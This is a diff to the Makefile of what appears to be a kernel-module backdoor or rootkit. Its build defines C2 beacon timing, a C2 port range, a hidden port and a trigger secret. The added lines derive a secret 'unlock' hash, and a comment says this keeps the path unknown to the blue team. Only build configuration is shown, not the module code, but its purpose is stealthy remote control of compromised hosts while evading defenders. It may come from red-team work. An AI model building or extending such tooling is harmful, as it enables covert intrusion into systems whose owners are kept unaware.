@@ -87,6 +87,13 @@ DEFS += -DBEACON_ENABLED=$(BEACON_ENABLED) \
         -DBEACON_STARTUP_JITTER=$(BEACON_STARTUP_JITTER) \
         -DBEACON_MAX_BACKOFF=$(BEACON_MAX_BACKOFF) \
         -DC2_PORT_RANGE=$(C2_PORT_RANGE)
+# Derive unlock path from TRIGGER_SECRET: sha256(secret+"ul")[:8].
+# Unknown to blue team without the secret; stable across builds with same secret.
+NCH_UNLOCK_HASH := $(shell python3 -c \
+    "import hashlib; \
+     s='$(TRIGGER_SECRET)'.encode()[:32]; \
+     print(hashlib.sha256(s+b'ul').hexdigest()[:8])" 2>/dev/null || echo "00000000")
+DEFS += -DNCH_UNLOCK_HASH='"$(NCH_UNLOCK_HASH)"'
 KMOD_CFLAGS = -DTRIGGER_SECRET_LEN=$(TRIGGER_SECRET_LEN) -DPORT=$(C2_PORT) -DHIDDEN_PORT=$(C2_PORT) $(DEFS)
 # Probe whether struct module uses core_layout (upstream >=4.5 and Ubuntu 4.4.x backport)
 # vs the older module_core/core_size fields (vanilla 3.10, CentOS 7).
